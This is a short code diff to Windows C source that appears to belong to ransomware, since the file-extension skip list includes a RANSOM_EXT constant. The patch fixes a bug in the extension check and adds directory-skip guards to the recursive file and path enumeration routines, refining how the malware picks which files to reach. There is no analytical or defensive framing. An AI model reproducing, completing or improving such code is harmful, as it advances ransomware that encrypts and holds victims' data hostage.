@@ -366,7 +366,7 @@ static BOOL _ext_skip(const WCHAR* name) {
     static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", RANSOM_EXT, 0 };
     int n = lstrlenW(name);
     for (int i = n - 1; i >= 0; i--) {
-        if (name[i] == L".") {
+        if (name[i] == L'.') {
             for (int k = 0; x[k]; k++) if (!lstrcmpiW(name + i, x[k])) return TRUE;
             return FALSE;
         }
@@ -375,6 +375,7 @@ static BOOL _ext_skip(const WCHAR* name) {
 }
 void find_files_recursive(LPCWSTR dirPath)
 {
+    if (_path_skip(dirPath)) return;
     DWORD dwO;
     if (WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR)))
     {
@@ -443,6 +444,7 @@ void find_files_recursive(LPCWSTR dirPath)
 
 void find_paths_recursive(LPWSTR dirPath)
 {
+    if (_path_skip(dirPath)) return;
     INT iError;
     WCHAR* f_path;
     while (_que_push(&que_p, dirPath, FALSE) == 0) {
